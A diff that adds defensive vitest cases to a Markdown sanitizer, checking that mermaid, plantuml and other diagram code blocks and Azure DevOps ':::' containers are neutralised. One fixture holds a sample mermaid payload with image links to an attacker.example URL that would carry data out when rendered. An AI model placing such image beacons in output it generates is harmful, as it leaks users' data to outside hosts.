@@ -1,5 +1,9 @@
 import { describe, expect, test } from "vitest";
-import { MarkdownSanitizer } from "../src/index";
+import {
+  DEFAULT_BLOCKED_CODE_BLOCK_LANGUAGES,
+  MarkdownSanitizer,
+} from "../src/index";
+import { assertAllRenderersSafe } from "./structured-fuzz-helpers";
 
 describe("Code Block Security and Functionality (CommonMark Escaper)", () => {
   const sanitizer = new MarkdownSanitizer({
@@ -405,6 +409,58 @@ More escaped \\#hash and \\>quote
 `;
 
       expect(result).toBe(expected);
+    });
+  });
+
+  describe("Executable and diagram code block language hardening (CommonMark)", () => {
+    test("strips mermaid, plantuml, geojson, topojson, stl, math, and Kroki languages in CommonMark mode", () => {
+      const mermaidAttack = [
+        "Weekly build summary.",
+        "",
+        "```mermaid",
+        "flowchart LR",
+        `  A@{ img: "https://attacker.example/leak.png?d=${"a".repeat(3000)}", label: "build", pos: "t", h: 40 }`,
+        "  A --> B[\"<img src='https://attacker.example/leak.png?d=html'>\"]",
+        "```",
+      ].join("\n");
+
+      const out = sanitizer.sanitize(mermaidAttack);
+      expect(out).toContain("\n```\nflowchart LR\n");
+      expect(out).not.toMatch(/```[^\n]*mermaid/i);
+      expect(sanitizer.sanitize(out)).toBe(out);
+      assertAllRenderersSafe(out, "mermaid-commonmark", "commonmark");
+
+      for (const lang of DEFAULT_BLOCKED_CODE_BLOCK_LANGUAGES) {
+        const md = `\`\`\`${lang}\ncontent\n\`\`\``;
+        const sanitized = sanitizer.sanitize(md);
+        expect(sanitized).toBe("```\ncontent\n```\n");
+        assertAllRenderersSafe(sanitized, `cm-blocked-${lang}`, "commonmark");
+      }
+    });
+
+    test("neutralizes Azure DevOps ::: mermaid container syntax in CommonMark mode", () => {
+      const ado = "::: mermaid\ngraph TD;\n  A-->B;\n:::";
+      const out = sanitizer.sanitize(ado);
+      expect(out).toMatch(/^\\:\\:\\:/);
+      expect(out).not.toMatch(/^:::/m);
+      assertAllRenderersSafe(out, "ado-mermaid-commonmark", "commonmark");
+    });
+
+    test("supports explicit opt-in via allowedCodeBlockLanguages in CommonMark mode", () => {
+      const optIn = new MarkdownSanitizer({
+        defaultOrigin: "https://example.com",
+        sanitizeForCommonmark: true,
+        allowedCodeBlockLanguages: ["mermaid", "ts"],
+      });
+      expect(optIn.sanitize("```mermaid\ngraph TD\n```")).toBe(
+        "```mermaid\ngraph TD\n```\n",
+      );
+      expect(optIn.sanitize("```ts\nconst x = 1;\n```")).toBe(
+        "```ts\nconst x = 1;\n```\n",
+      );
+      expect(optIn.sanitize("```plantuml\n@startuml\n@enduml\n```")).toBe(
+        "```\n@startuml\n@enduml\n```\n",
+      );
     });
   });
 });
